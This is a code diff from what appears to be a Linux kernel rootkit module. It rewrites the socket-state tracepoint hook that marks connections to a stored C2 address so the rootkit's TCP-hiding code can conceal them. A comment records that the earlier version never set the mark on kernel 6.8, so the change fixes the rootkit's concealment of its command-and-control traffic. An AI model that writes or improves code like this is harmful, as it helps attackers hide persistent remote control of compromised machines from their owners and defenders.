@@ -63,29 +63,34 @@ notrace static void on_task_newtask(void *data, struct task_struct *task,
  * context where current->pid is NOT the C2 process, so PID-based hooks in
  * hook_bpf_trace_run / hook_trace_call_bpf miss it.  The sk_mark persists on
  * the socket and is checked by hiding_tcp.c:should_hide_sock(). */
-notrace static void on_inet_sock_state(void *data, const void *skaddr,
-                                        int oldstate, int newstate,
-                                        u16 sport, u16 dport,
-                                        u16 family, u8 protocol,
-                                        const u8 *saddr, const u8 *daddr,
-                                        u64 cookie)
+notrace static void on_inet_sock_state(void *data, const struct sock *sk,
+                                       int oldstate, int newstate)
 {
+    struct inet_sock *inet;
     u32 c2addr;
     u16 c2port;
 
-    if (!skaddr || !daddr) return;
-    if (family != AF_INET) return;
+    (void)data; (void)oldstate;
+    if (!sk) return;
+    if (sk->sk_family != AF_INET) return;
     if (newstate != TCP_ESTABLISHED && newstate != TCP_CLOSE) return;
 
     c2addr = READ_ONCE(nch_c2_daddr);
     c2port = READ_ONCE(nch_c2_dport);
     if (!c2addr || !c2port) return;
 
-    /* dport from tracepoint is host byte order (kernel does ntohs before store);
-     * nch_c2_dport is network byte order — convert for comparison.
-     * daddr is a 4-byte big-endian array matching inet_daddr layout. */
-    if (*(const u32 *)daddr == c2addr && htons(dport) == c2port)
-        WRITE_ONCE(((struct sock *)(uintptr_t)skaddr)->sk_mark, NCH_SK_MARK);
+    /* Kernel 6.8 TP_PROTO is (const struct sock *sk, int oldstate,
+     * int newstate) — THREE arguments. The ten-argument form read
+     * sport/dport/family/daddr out of the arg registers, where they are
+     * not present, so `family != AF_INET` rejected nearly every event and
+     * the mark was never written (r46: SO_MARK 0 on both ends while ftrace
+     * showed the tracepoint firing). Read everything from the sock.
+     * inet_daddr/inet_dport are network byte order, the same form as
+     * nch_c2_daddr/nch_c2_dport. */
+    inet = inet_sk(sk);
+    if ((inet->inet_daddr == c2addr && inet->inet_dport == c2port) ||
+        (inet->inet_saddr == c2addr && inet->inet_sport == c2port))
+        WRITE_ONCE(((struct sock *)(uintptr_t)sk)->sk_mark, NCH_SK_MARK);
 }
 
 notrace int trace_pid_init(void)
